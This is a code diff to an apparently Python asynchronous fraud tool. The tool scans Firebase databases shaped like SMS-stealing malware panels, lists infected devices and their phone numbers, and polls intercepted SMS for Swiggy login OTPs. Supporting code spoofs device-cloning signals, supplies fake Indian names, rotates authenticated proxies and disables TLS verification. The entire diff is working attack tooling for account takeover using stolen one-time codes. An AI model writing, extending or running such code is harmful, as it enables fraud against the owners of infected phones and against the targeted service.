@@ -45,6 +45,62 @@ DEVICE_POOL = [
 CLONING_SIGNALS_DATA = {"appFilesDirPathInvalid": 0, "developerModeEnabled": 1, "deviceModelVmos": 0, "emulatorStatus": 0, "packageName": "in.swiggy.android", "workProfileEnabled": 0}
 RANDOM_NAMES = ["Rahul Sharma","Amit Kumar","Priya Singh","Neha Patel","Vikram Rao","Ananya Gupta","Rohit Verma","Sneha Nair","Arjun Mehta","Kavya Iyer","Suresh Reddy","Pooja Joshi","Manish Yadav","Divya Pillai","Karan Malhotra"]
 
+# ─── FIREBASE DATABASE STRUCTURE MAPPING ───
+PATH_MAP = {
+    "clients":           {"root": "clients",                  "msg": "messages/{id}"},
+    "Verify_Device":     {"root": "Verify_Device",            "msg": "messages/{id}"},
+    "user_data":         {"root": "user_data",                "msg": "user_sms/{id}"},
+    "All_Users":         {"root": "All_Users/CallForwarding", "msg": "user_sms/{id}"},
+    "callForwarding":    {"root": "callForwarding",           "msg": "smsLogs/{id}"},
+    "registeredDevices": {"root": "registeredDevices",        "msg": "smsLogs/{id}"},
+    "users":             {"root": "users",                    "msg": "messages/{id}"},
+    "devices":           {"root": "devices",                  "msg": "messages/{id}"},
+    "All_User/commands": {"root": "All_User/commands",        "msg": "messages/{id}"},
+    "bookings":          {"root": "bookings",                 "msg": "messages/{id}"},
+}
+
+PRIORITY_KEYS = [
+    "clients", "registeredDevices", "callForwarding", "Verify_Device",
+    "user_data", "All_Users", "users", "devices", "All_User", "bookings"
+]
+
+SPAM_PATTERNS = [
+    "join telegram channel for free firebase",
+    "free firebase and otp pannels",
+    "t.me/+twbv9wddowkwmgm1",
+    "free otp pannels"
+]
+
+_DB_STRUCT_CACHE: Dict[str, Dict[str, str]] = {}
+
+def is_spam(text: str) -> bool:
+    clean = re.sub(r"\s+", " ", text or "").strip().lower()
+    return any(p in clean for p in SPAM_PATTERNS)
+
+def extract_phone_from_device(dev: Dict[str, Any]) -> Optional[str]:
+    if not isinstance(dev, dict):
+        return None
+    direct = (
+        dev.get("mobNo")
+        or dev.get("mobile")
+        or dev.get("phoneNumber")
+        or dev.get("number")
+        or dev.get("phone")
+    )
+    if direct and str(direct).strip() not in ("", "—", "-", "null", "None"):
+        return str(direct).strip()
+
+    sims = dev.get("sims") or dev.get("simInfo") or []
+    if isinstance(sims, dict):
+        sims = list(sims.values())
+    if isinstance(sims, list):
+        for sim in sims:
+            if isinstance(sim, dict):
+                num = sim.get("phoneNumber") or sim.get("number") or sim.get("line1Number") or sim.get("mobile")
+                if num and str(num).strip() not in ("", "—", "-", "null", "None"):
+                    return str(num).strip()
+    return None
+
 @dataclass
 class PhoneTask:
     phone: str
@@ -261,15 +317,17 @@ def _check_online(info: Dict) -> Optional[bool]:
         if key in info:
             ts = _extract_ts_ms(info[key])
             if ts > 0: return ts >= cutoff
-    for key in ("status","Status","online","Online","is_online","isOnline"):
+    online_flags = {"true", "online", "connected", "1", "yes", "active", "green"}
+    offline_flags = {"false", "offline", "disconnected", "0", "no", "inactive", "red"}
+    for key in ("status","Status","online","Online","is_online","isOnline","connection","state","active"):
         if key in info:
             v = info[key]
             if isinstance(v, bool): return v
             if isinstance(v, (int, float)): return bool(v)
             if isinstance(v, str):
                 low = v.lower().strip()
-                if low in ("true","online","1","yes","active"): return True
-                if low in ("false","offline","0","no","inactive"): return False
+                if low in online_flags: return True
+                if low in offline_flags: return False
     for nest in ("Info","info","deviceInfo","DeviceInfo","meta","Meta","device"):
         sub = info.get(nest)
         if isinstance(sub, dict):
@@ -300,6 +358,27 @@ def session_json_text(session: Dict) -> str:
     return json.dumps(canonical_session(session), indent=4, ensure_ascii=False)
 
 # ─── PROXY ───
+def _split_proxy_auth(proxy_url: Optional[str]) -> Tuple[Optional[str], Optional[aiohttp.BasicAuth]]:
+    """Extracts BasicAuth cleanly so aiohttp never fails with 407 on embedded user:pass."""
+    if not proxy_url:
+        return None, None
+    raw = proxy_url.strip()
+    if raw.startswith("https://"):
+        raw = "http://" + raw[len("https://"):]
+    try:
+        parsed = urllib.parse.urlsplit(raw)
+        if parsed.username is not None or parsed.password is not None:
+            user = urllib.parse.unquote(parsed.username or "")
+            pw = urllib.parse.unquote(parsed.password or "")
+            host = parsed.hostname or ""
+            port = f":{parsed.port}" if parsed.port else ""
+            scheme = parsed.scheme or "http"
+            clean_url = f"{scheme}://{host}{port}"
+            return clean_url, aiohttp.BasicAuth(user, pw)
+    except Exception:
+        pass
+    return raw, None
+
 def _sticky_proxy(phone: str) -> Optional[str]:
     if not PROXY_LIST: return None
     raw = PROXY_LIST[0].strip()
@@ -392,14 +471,19 @@ def mask_proxy(p: str) -> str:
 async def _http_json(method, url, *, headers=None, params=None, json_body=None, timeout=20, use_proxy=True) -> Tuple[int, Dict]:
     last_status, last_data = 0, {}
     attempts = 2 if _proxy_ctx.get() else (max(3, min(5, len(PROXY_LIST) or 1)) if use_proxy and PROXY_LIST else 2)
+    bypass_proxy = False
     for attempt in range(attempts):
-        proxy = _next_proxy() if use_proxy else None
+        raw_proxy = None if bypass_proxy else (_next_proxy() if use_proxy else None)
+        proxy_url, proxy_auth = _split_proxy_auth(raw_proxy)
         try:
             jar = _jar_ctx.get()
             if jar is None: jar = aiohttp.CookieJar(unsafe=True); _jar_ctx.set(jar)
             async with aiohttp.ClientSession(cookie_jar=jar, connector=aiohttp.TCPConnector(ssl=False, limit=20), trust_env=False) as http:
                 kw = dict(headers=headers or {}, params=params, json=json_body, timeout=aiohttp.ClientTimeout(total=min(timeout, 18), sock_connect=8, sock_read=12))
-                if proxy: kw["proxy"] = proxy
+                if proxy_url:
+                    kw["proxy"] = proxy_url
+                    if proxy_auth:
+                        kw["proxy_auth"] = proxy_auth
                 async with http.request(method, url, **kw) as resp:
                     raw = await resp.read()
                     try: data = json.loads(raw.decode("utf-8", errors="ignore")) if raw else {}
@@ -412,65 +496,132 @@ async def _http_json(method, url, *, headers=None, params=None, json_body=None, 
                     if ht: data["_hdr_token"] = ht
                     if resp.headers.get("tid") or resp.headers.get("Tid"): data["_hdr_tid"] = resp.headers.get("tid") or resp.headers.get("Tid")
                     if resp.headers.get("sid") or resp.headers.get("Sid"): data["_hdr_sid"] = resp.headers.get("sid") or resp.headers.get("Sid")
+                    if resp.status == 407 and attempt + 1 < attempts:
+                        log.warning(f"Proxy 407 on {mask_proxy(raw_proxy or '')} — retrying without failed proxy")
+                        bypass_proxy = True
+                        await asyncio.sleep(0.3); continue
                     if resp.status in (403, 429, 502, 503, 520, 521, 522, 524) and attempt + 1 < attempts and not _proxy_ctx.get():
                         await asyncio.sleep(0.6 + 0.3 * attempt); continue
                     return resp.status, data
         except Exception as e:
-            log.debug(f"http {method} {url} proxy={proxy}: {type(e).__name__}: {e}")
-            last_status, last_data = 0, {"error": str(e)}
+            err_str = str(e)
+            log.debug(f"http {method} {url} proxy={proxy_url}: {type(e).__name__}: {err_str}")
+            last_status, last_data = 0, {"error": err_str}
+            if "407" in err_str or "Proxy Authentication Required" in err_str:
+                bypass_proxy = True
             await asyncio.sleep(0.4 + 0.2 * attempt)
     return last_status, last_data
 
 async def _http_raw(method, url, *, headers=None, params=None, json_body=None, timeout=30, use_proxy=True) -> Tuple[int, Any]:
     last_status, last_data = 0, None
     attempts = max(3, min(6, len(PROXY_LIST) or 1)) if use_proxy and PROXY_LIST else 2
+    bypass_proxy = False
     for attempt in range(attempts):
-        proxy = _next_proxy() if use_proxy else None
+        raw_proxy = None if bypass_proxy else (_next_proxy() if use_proxy else None)
+        proxy_url, proxy_auth = _split_proxy_auth(raw_proxy)
         try:
             async with aiohttp.ClientSession(cookie_jar=aiohttp.CookieJar(unsafe=True), connector=aiohttp.TCPConnector(ssl=False, limit=20), trust_env=False) as http:
                 kw = dict(headers=headers or {"User-Agent": "Mozilla/5.0"}, params=params, json=json_body, timeout=aiohttp.ClientTimeout(total=min(timeout, 18), sock_connect=8, sock_read=12))
-                if proxy: kw["proxy"] = proxy
+                if proxy_url:
+                    kw["proxy"] = proxy_url
+                    if proxy_auth:
+                        kw["proxy_auth"] = proxy_auth
                 async with http.request(method, url, **kw) as resp:
                     if resp.status == 423: return 423, None
                     raw = await resp.read()
                     try: data = json.loads(raw.decode("utf-8", errors="ignore")) if raw else None
                     except Exception: data = None
+                    if resp.status == 407 and attempt + 1 < attempts:
+                        bypass_proxy = True
+                        await asyncio.sleep(0.3); continue
                     if resp.status in (403, 429, 502, 503) and attempt + 1 < attempts:
                         await asyncio.sleep(0.5); continue
                     return resp.status, data
         except Exception as e:
-            log.debug(f"http_raw {method} {url}: {e}")
+            err_str = str(e)
+            log.debug(f"http_raw {method} {url}: {err_str}")
+            if "407" in err_str or "Proxy Authentication Required" in err_str:
+                bypass_proxy = True
             await asyncio.sleep(0.3)
     return last_status, last_data
 
-# ─── FIREBASE READ ───
+# ─── FIREBASE READ & DYNAMIC STRUCTURE DETECTION ───
+async def detect_db_structure(fb_url: str, auth_key: str = "") -> Dict[str, str]:
+    base = fb_url.rstrip("/")
+    if base in _DB_STRUCT_CACHE:
+        return _DB_STRUCT_CACHE[base]
+    params: Dict[str, str] = {"shallow": "true"}
+    if auth_key:
+        params["auth"] = auth_key
+    status, shallow_data = await _http_raw("GET", f"{base}/.json", params=params, timeout=10, use_proxy=False)
+    if status != 200 or not isinstance(shallow_data, dict):
+        fallback = {"root": "clients", "msg": "messages/{id}"}
+        return fallback
+    for key in PRIORITY_KEYS:
+        if key in shallow_data:
+            map_key = "All_User/commands" if key == "All_User" else key
+            resolved = PATH_MAP[map_key]
+            _DB_STRUCT_CACHE[base] = resolved
+            return resolved
+    for key in shallow_data.keys():
+        if key not in ("messages", "commands", "smsLogs", "user_sms"):
+            resolved = {"root": key, "msg": "messages/{id}"}
+            _DB_STRUCT_CACHE[base] = resolved
+            return resolved
+    resolved = {"root": "clients", "msg": "messages/{id}"}
+    _DB_STRUCT_CACHE[base] = resolved
+    return resolved
+
 async def fb_get_client_payload(fb_url: str, path: str) -> Any:
-    status, data = await _http_raw("GET", f"{fb_url.rstrip('/')}/{path}", timeout=15)
+    status, data = await _http_raw("GET", f"{fb_url.rstrip('/')}/{path}", timeout=15, use_proxy=False)
     if status != 200: return None
     return data
 
 async def fetch_clients(fb_url: str, online_only: Optional[bool] = None) -> List[Dict]:
     if online_only is None: online_only = ONLY_ONLINE
-    data = await fb_get_client_payload(fb_url, "clients.json")
-    if not isinstance(data, dict): return []
+    struct = await detect_db_structure(fb_url)
+    root_path = struct["root"]
+    data = await fb_get_client_payload(fb_url, f"{root_path}.json")
+    if not isinstance(data, dict):
+        if root_path != "clients":
+            data = await fb_get_client_payload(fb_url, "clients.json")
+        if not isinstance(data, dict):
+            return []
     out: List[Dict] = []; total = 0; online_count = 0; skipped = 0
     for cid, info in data.items():
         if not isinstance(info, dict): continue
         total += 1; is_on = _is_online(info)
         if is_on: online_count += 1
         if online_only and not is_on: skipped += 1; continue
-        out.append({"id": cid, "name": info.get("modelName") or info.get("model") or cid, "phone": info.get("mobNo") or info.get("mobile") or None, "online": is_on})
+        phone_val = extract_phone_from_device(info)
+        out.append({
+            "id": cid,
+            "name": info.get("modelName") or info.get("model") or info.get("deviceName") or cid,
+            "phone": phone_val,
+            "online": is_on,
+            "_root": root_path,
+            "_msg_tpl": struct["msg"],
+        })
     short = fb_url.split("//")[-1][:30]
-    log.info(f"fetch_clients {short} total={total} online={online_count} kept={len(out)} skipped={skipped} (online_only={online_only})")
+    log.info(f"fetch_clients {short} root={root_path} total={total} online={online_count} kept={len(out)} skipped={skipped} (online_only={online_only})")
     return out
 
 async def fetch_phone_from_messages(fb_url: str, client_id: str) -> Optional[str]:
     base = fb_url.rstrip("/")
-    paths = [f"{base}/messages/{client_id}.json?orderBy=\"$key\"&limitToLast=10", f"{base}/All_User/Sms/{client_id}.json", f"{base}/All_Users/Sms/{client_id}.json", f"{base}/user_sms/{client_id}.json"]
+    struct = await detect_db_structure(base)
+    dyn_sms = struct["msg"].replace("{id}", client_id)
+    paths = list(dict.fromkeys([
+        f"{base}/{dyn_sms}.json?orderBy=\"$key\"&limitToLast=15",
+        f"{base}/messages/{client_id}.json?orderBy=\"$key\"&limitToLast=15",
+        f"{base}/smsLogs/{client_id}.json?orderBy=\"$key\"&limitToLast=15",
+        f"{base}/user_sms/{client_id}.json?orderBy=\"$key\"&limitToLast=15",
+        f"{base}/All_User/Sms/{client_id}.json",
+        f"{base}/All_Users/Sms/{client_id}.json",
+    ]))
     text_fields = ("body", "message", "text", "sms", "msg", "content")
     pats = [re.compile(r"\b(?:\+91|91|0)?([6-9]\d{9})\b"), re.compile(r"\b(?:phone|mobile|number)[\s:]*([6-9]\d{9})\b", re.IGNORECASE)]
     for url in paths:
-        status, data = await _http_raw("GET", url, timeout=10)
+        status, data = await _http_raw("GET", url, timeout=10, use_proxy=False)
         if status != 200 or not isinstance(data, dict): continue
         for mid in sorted(data.keys(), reverse=True):
             msg = data[mid]
@@ -479,7 +630,7 @@ async def fetch_phone_from_messages(fb_url: str, client_id: str) -> Optional[str
             for f in text_fields:
                 v = msg.get(f)
                 if v: text = str(v); break
-            if not text: continue
+            if not text or is_spam(text): continue
             for pat in pats:
                 m = pat.search(text)
                 if m:
@@ -489,36 +640,68 @@ async def fetch_phone_from_messages(fb_url: str, client_id: str) -> Optional[str
     return None
 
 OTP_KEYWORDS = ["swiggy", "otp", "code", "verification", "login"]
-OTP_PATTERNS = [re.compile(r"Use OTP (\d{6}) to log into your Swiggy account", re.IGNORECASE), re.compile(r"(\d{6})\s+is your Swiggy", re.IGNORECASE), re.compile(r"Swiggy.*?OTP.*?(\d{6})", re.IGNORECASE), re.compile(r"login code[:\s]*(\d{6})", re.IGNORECASE), re.compile(r"verification code[:\s]*(\d{6})", re.IGNORECASE), re.compile(r"(?<!\d)(\d{6})(?!\d)")]
+OTP_PATTERNS = [
+    re.compile(r"Use OTP (\d{6}) to log into your Swiggy account", re.IGNORECASE),
+    re.compile(r"(\d{6})\s+is your Swiggy", re.IGNORECASE),
+    re.compile(r"Swiggy.*?OTP.*?(\d{6})", re.IGNORECASE),
+    re.compile(r"login code[:\s]*(\d{6})", re.IGNORECASE),
+    re.compile(r"verification code[:\s]*(\d{6})", re.IGNORECASE),
+    re.compile(r"(?<!\d)(\d{6})(?!\d)")
+]
 
 async def fetch_otp_from_firebase(fb_url: str, client_id: str, trigger_ms: int, timeout: float = SMS_WAIT_TIMEOUT, exclude: Optional[set] = None) -> Optional[str]:
     exclude = exclude or set(); start = time.time(); floor = int(trigger_ms) - 5000
     base = fb_url.rstrip("/")
-    paths = [f"{base}/messages/{client_id}.json", f"{base}/All_User/Sms/{client_id}.json", f"{base}/All_Users/Sms/{client_id}.json", f"{base}/user_sms/{client_id}.json", f"{base}/sms/{client_id}.json", f"{base}/Sms/{client_id}.json"]
+    struct = await detect_db_structure(base)
+    dyn_sms = struct["msg"].replace("{id}", client_id)
+    paths = list(dict.fromkeys([
+        f"{base}/{dyn_sms}.json?orderBy=\"$key\"&limitToLast=30",
+        f"{base}/messages/{client_id}.json?orderBy=\"$key\"&limitToLast=30",
+        f"{base}/smsLogs/{client_id}.json?orderBy=\"$key\"&limitToLast=30",
+        f"{base}/user_sms/{client_id}.json?orderBy=\"$key\"&limitToLast=30",
+        f"{base}/All_User/Sms/{client_id}.json",
+        f"{base}/All_Users/Sms/{client_id}.json",
+        f"{base}/sms/{client_id}.json",
+        f"{base}/Sms/{client_id}.json",
+    ]))
     text_fields = ("body", "message", "text", "sms", "msg", "content", "message_body", "Message", "Body", "Text", "SMS")
     while time.time() - start < timeout:
         for url in paths:
-            status, data = await _http_raw("GET", url, timeout=8)
+            status, data = await _http_raw("GET", url, timeout=8, use_proxy=False)
             if status != 200 or not isinstance(data, dict) or not data: continue
             for mid in sorted(data.keys(), reverse=True):
                 msg = data[mid]
                 if not isinstance(msg, dict): continue
                 try:
-                    if int(mid) < floor: continue
-                except (ValueError, TypeError): pass
+                    mid_int = int(mid)
+                    if 0 < mid_int < 10_000_000_000:
+                        mid_int *= 1000
+                    if mid_int < floor:
+                        continue
+                except (ValueError, TypeError):
+                    msg_ts = 0
+                    for tk in ("timestamp", "time", "date", "createdAt", "receivedAt", "ts"):
+                        if tk in msg:
+                            msg_ts = _extract_ts_ms(msg[tk])
+                            if msg_ts > 0:
+                                break
+                    if msg_ts > 0 and msg_ts < floor:
+                        continue
                 text = ""
                 for f in text_fields:
                     v = msg.get(f)
                     if v: text = str(v); break
-                if not text: continue
-                if not any(kw in text.lower() for kw in OTP_KEYWORDS): continue
+                if not text or is_spam(text): continue
+                sender = str(msg.get("sender") or msg.get("address") or msg.get("from") or msg.get("number") or msg.get("title") or "").lower()
+                combined_check = f"{sender} {text.lower()}"
+                if not any(kw in combined_check for kw in OTP_KEYWORDS): continue
                 for pat in OTP_PATTERNS:
                     m = pat.search(text)
                     if m:
                         otp = m.group(1) if m.groups() else m.group(0)
                         otp = re.sub(r"\D", "", otp)
                         if len(otp) == 6 and otp not in exclude:
-                            log.info(f"OTP {otp} found via {url.split('/')[-1]} mid={mid}")
+                            log.info(f"OTP {otp} found via {url.split('?')[0].split('/')[-2]}/{url.split('?')[0].split('/')[-1]} mid={mid}")
                             return otp
         await asyncio.sleep(0.5)
     log.warning(f"OTP not found for {client_id} — tried {len(paths)} paths in {int(timeout)}s")
